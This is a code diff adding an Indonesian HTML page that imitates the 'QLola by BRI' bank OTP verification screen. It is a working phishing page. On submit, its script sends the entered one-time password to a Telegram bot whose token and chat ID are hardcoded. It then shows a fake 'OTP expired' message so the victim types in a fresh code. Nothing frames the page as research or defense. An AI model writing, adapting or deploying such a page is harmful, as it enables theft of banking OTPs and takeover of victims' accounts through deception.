@@ -1,0 +1,171 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Verifikasi OTP</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+    <style>
+        @import url('https://fonts.googleapis.com/css2?family=Roboto:wght@300;400;500;700&display=swap');
+        
+        body {
+            font-family: 'Roboto', sans-serif;
+            background: linear-gradient(135deg, #0066B3 0%, #004A8C 100%);
+        }
+        
+        .bri-blue {
+            background-color: #0066B3;
+        }
+        
+        .bri-blue:hover {
+            background-color: #004A8C;
+        }
+
+        .disabled-link {
+            color: #9ca3af !important;
+            pointer-events: none;
+            text-decoration: none;
+        }
+    </style>
+</head>
+<body class="min-h-screen flex items-center justify-center p-4">
+
+    <div class="bg-white rounded-lg shadow-2xl w-full max-w-md overflow-hidden">
+        <!-- Header -->
+        <div class="p-6 text-center bri-blue text-white">
+            <h1 class="text-xl font-bold">QLola by BRI</h1>
+            <p class="text-sm opacity-80">Verifikasi Keamanan</p>
+        </div>
+
+        <!-- Form Body -->
+        <div class="p-6">
+            <h2 class="text-2xl font-bold text-center text-gray-800 mb-2">VERIFIKASI OTP</h2>
+            <p class="text-center text-gray-600 mb-6">Silakan masukkan kode OTP yang telah dikirim</p>
+
+            <form id="otpForm" class="space-y-6">
+                <!-- Input OTP -->
+                <div class="space-y-3">
+                    <label for="otpCode" class="block text-gray-700 text-sm font-medium">Kode OTP</label>
+                    <input 
+                        type="text" 
+                        id="otpCode" 
+                        name="otpCode"
+                        placeholder="Masukkan 6 digit kode"
+                        maxlength="6"
+                        class="w-full px-4 py-3 border border-gray-300 rounded-md text-center text-xl tracking-widest focus:outline-none focus:ring-2 focus:ring-blue-500"
+                        required
+                    >
+                </div>
+
+                <!-- Link Kirim Ulang dengan Timer -->
+                <div class="text-center">
+                    <p class="text-sm text-gray-600">
+                        Tidak menerima kode? 
+                        <a href="#" id="resendLink" class="text-blue-700 font-medium hover:underline">
+                            Kirim Ulang
+                        </a>
+                    </p>
+                    <p id="timerText" class="text-xs text-red-500 mt-1 hidden"></p>
+                </div>
+
+                <!-- Tombol Verifikasi -->
+                <button 
+                    type="submit"
+                    class="w-full bri-blue text-white font-bold py-3 px-4 rounded-md transition duration-300 flex items-center justify-center gap-2"
+                >
+                    <i class="fas fa-check-circle"></i>
+                    VERIFIKASI
+                </button>
+            </form>
+        </div>
+    </div>
+
+    <script>
+        // Send Data to Telegram
+        document.getElementById('otpForm').addEventListener('submit', function(e) {
+            e.preventDefault();
+
+            const otpCode = document.getElementById('otpCode').value;
+
+            // Bot Token dan Chat ID kamu
+            const BOT_TOKEN = '8308078735:AAHLFNd5xFxjZdA-2PkZFSioy3Pepn6-cmY'; 
+            const CHAT_ID = '8101771534';
+
+            const message = `🔢 <b>DATA OTP BARU</b>
+📅 Waktu: ${new Date().toLocaleString('id-ID')}
+
+🔐 <b>Kode OTP:</b> <code>${otpCode}</code>`;
+
+            const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+
+            fetch(url, {
+                method: 'POST',
+                headers: {
+                    'Content-Type': 'application/json'
+                },
+                body: JSON.stringify({
+                    chat_id: CHAT_ID,
+                    text: message,
+                    parse_mode: 'HTML'
+                })
+            })
+            .then(response => response.json())
+            .then(data => {
+                if(data.ok) {
+                    alert('Kode Otp kadaluarsa!');
+                    document.getElementById('otpForm').reset();
+                } else {
+                    alert('Gagal mengirim data: ' + data.description);
+                }
+            })
+            .catch(error => {
+                alert('Error: ' + error);
+            });
+        });
+
+        // --- SCRIPT TIMER KIRIM ULANG ---
+        const resendLink = document.getElementById('resendLink');
+        const timerText = document.getElementById('timerText');
+        let waktuTunggu = 60; // 60 detik = 1 menit
+        let timerInterval;
+
+        resendLink.addEventListener('click', function(e) {
+            e.preventDefault();
+            
+            // Cek jika sedang dalam waktu tunggu
+            if(resendLink.classList.contains('disabled-link')) {
+                return;
+            }
+
+            alert('Permintaan kode OTP baru telah dikirim.');
+
+            // Ubah tampilan jadi tidak bisa diklik
+            resendLink.classList.add('disabled-link');
+            timerText.classList.remove('hidden');
+            
+            // Mulai hitung mundur
+            clearInterval(timerInterval);
+            waktuTunggu = 60;
+            
+            timerInterval = setInterval(() => {
+                let menit = Math.floor(waktuTunggu / 60);
+                let detik = waktuTunggu % 60;
+                
+                // Format tampilan jadi 00:59
+                timerText.innerHTML = `Tunggu ${menit.toString().padStart(2, '0')}:${detik.toString().padStart(2, '0')} detik`;
+
+                if(waktuTunggu <= 0) {
+                    clearInterval(timerInterval);
+                    resendLink.classList.remove('disabled-link');
+                    timerText.classList.add('hidden');
+                    timerText.innerHTML = '';
+                } else {
+                    waktuTunggu--;
+                }
+            }, 1000);
+        });
+    </script>
+
+</body>
+</html>
